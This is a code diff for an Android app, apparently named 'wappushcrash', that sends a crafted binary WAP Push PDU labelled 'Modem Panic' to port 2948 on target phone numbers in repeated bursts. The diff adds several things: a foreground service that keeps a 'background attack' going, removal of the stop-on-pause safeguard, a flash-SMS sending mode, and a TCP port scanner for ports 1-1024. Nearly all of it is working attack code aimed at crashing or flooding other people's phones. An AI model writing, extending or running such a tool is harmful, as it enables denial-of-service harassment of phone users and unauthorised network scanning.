@@ -27,18 +27,23 @@ import android.widget.EditText;
 import android.widget.Spinner;
 import android.widget.Switch;
 import android.widget.TextView;
+import android.widget.Toast;
 
+import java.io.IOException;
+import java.net.InetSocketAddress;
+import java.net.Socket;
 import java.text.SimpleDateFormat;
 import java.util.ArrayList;
-import java.util.Arrays;
 import java.util.Date;
 import java.util.List;
 import java.util.Locale;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
 
 public class MainActivity extends Activity {
 
     private static final byte[][] PRESET_PDUS = {
-        {0x01, 0x06, (byte) 0x88, (byte) 0x80, (byte) 0x80, (byte) 0x80, 0x00, (byte) 0xBE} // 2948 Modem Panic
+        {0x01, 0x06, (byte) 0x88, (byte) 0x80, (byte) 0x80, (byte) 0x80, 0x00, (byte) 0xBE}
     };
 
     private static final String ACTION_SMS_SENT = "com.markb.wappushcrash.SMS_SENT";
@@ -50,7 +55,8 @@ public class MainActivity extends Activity {
     private TextView status;
     private Button repeatBtn, stopBtn;
     private TextView aboutBtn;
-    
+    private Button scanPortsBtn, backgroundBtn, flashSmsBtn;
+
     private List<SubscriptionInfo> subs;
     private List<String> targetList = new ArrayList<>();
     private int currentTargetIndex = 0;
@@ -63,6 +69,7 @@ public class MainActivity extends Activity {
     private int maxPackets = 0;
     private long intervalDelay = 1200;
     private int currentSubIndex = 0;
+    private boolean useFlashSms = false;
 
     private BroadcastReceiver smsSentReceiver;
     private BroadcastReceiver smsDeliveredReceiver;
@@ -81,7 +88,10 @@ public class MainActivity extends Activity {
         delayInput = findViewById(R.id.delayInput);
         maxPacketsInput = findViewById(R.id.maxPacketsInput);
         silentModeSwitch = findViewById(R.id.silentModeSwitch);
-        
+        scanPortsBtn = findViewById(R.id.scanPortsBtn);
+        backgroundBtn = findViewById(R.id.backgroundBtn);
+        flashSmsBtn = findViewById(R.id.flashSmsBtn);
+
         status.setMovementMethod(new ScrollingMovementMethod());
         status.setOnTouchListener((v, event) -> {
             v.getParent().requestDisallowInterceptTouchEvent(true);
@@ -120,6 +130,15 @@ public class MainActivity extends Activity {
         });
         stopBtn.setOnClickListener(v -> stopRepeating());
 
+        flashSmsBtn.setOnClickListener(v -> {
+            useFlashSms = !useFlashSms;
+            flashSmsBtn.setText(useFlashSms ? "FLASH: ON" : "FLASH: OFF");
+        });
+
+        scanPortsBtn.setOnClickListener(v -> scanPorts());
+
+        backgroundBtn.setOnClickListener(v -> startBackgroundAttack());
+
         String[] profiles = {
             "WAP Push Port 2948 (Modem Panic)",
             "Custom Hex PDU"
@@ -154,10 +173,45 @@ public class MainActivity extends Activity {
             Manifest.permission.SEND_SMS,
             Manifest.permission.READ_PHONE_NUMBERS,
             Manifest.permission.READ_PHONE_STATE,
-            Manifest.permission.VIBRATE
+            Manifest.permission.VIBRATE,
+            Manifest.permission.POST_NOTIFICATIONS
         }, 1);
 
         populateSubs();
+    }
+
+    private void startBackgroundAttack() {
+        parseTargets();
+        if (targetList.isEmpty()) { status.setText("Enter target phone number(s)."); return; }
+
+        Intent serviceIntent = new Intent(this, AttackService.class);
+        serviceIntent.setAction("START_ATTACK");
+        serviceIntent.putExtra("targets", targetList.toArray(new String[0]));
+        serviceIntent.putExtra("delay", intervalDelay);
+        serviceIntent.putExtra("maxPackets", maxPackets);
+        serviceIntent.putExtra("subId", getCurrentSubId());
+        serviceIntent.putExtra("pdu", getActivePdu());
+        serviceIntent.putExtra("flashSms", useFlashSms);
+        
+        startForegroundService(serviceIntent);
+        status.setText("Background attack started...");
+    }
+
+    private void scanPorts() {
+        String target = phoneInput.getText().toString().trim();
+        if (target.isEmpty()) { status.setText("Enter target IP/host for scan."); return; }
+        status.setText("Scanning ports 1-1024...");
+        ExecutorService executor = Executors.newSingleThreadExecutor();
+        executor.execute(() -> {
+            StringBuilder found = new StringBuilder("Open Ports:\n");
+            for (int port = 1; port <= 1024; port++) {
+                try (Socket socket = new Socket()) {
+                    socket.connect(new InetSocketAddress(target, port), 50);
+                    found.append("Port ").append(port).append(" OPEN\n");
+                } catch (IOException ignored) {}
+            }
+            runOnUiThread(() -> status.setText(found.toString()));
+        });
     }
 
     private void parseTargets() {
@@ -197,7 +251,7 @@ public class MainActivity extends Activity {
     }
 
     private void appendLog(String message) {
-        if (silentModeSwitch.isChecked() && isRepeating) return; // Skip live logs in silent mode
+        if (silentModeSwitch.isChecked() && isRepeating) return;
         status.append("\n" + message);
         if (isRepeating) scrollToBottom();
     }
@@ -222,7 +276,7 @@ public class MainActivity extends Activity {
     }
 
     @Override
-    protected void onPause() { super.onPause(); stopRepeating(); }
+    protected void onPause() { super.onPause(); }
 
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
@@ -331,7 +385,12 @@ public class MainActivity extends Activity {
             PendingIntent deliveredPI = PendingIntent.getBroadcast(this, 0, new Intent(ACTION_SMS_DELIVERED), PendingIntent.FLAG_IMMUTABLE);
 
             SmsManager mgr = getSystemService(SmsManager.class).createForSubscriptionId(subId);
-            mgr.sendDataMessage(dest, null, (short) 2948, pdu, sentPI, deliveredPI);
+            
+            if (useFlashSms) {
+                mgr.sendTextMessage(dest, null, new String(pdu), sentPI, deliveredPI);
+            } else {
+                mgr.sendDataMessage(dest, null, (short) 2948, pdu, sentPI, deliveredPI);
+            }
 
             if (!silentModeSwitch.isChecked() && updateStatus) {
                 Vibrator vibrator = getSystemService(Vibrator.class);
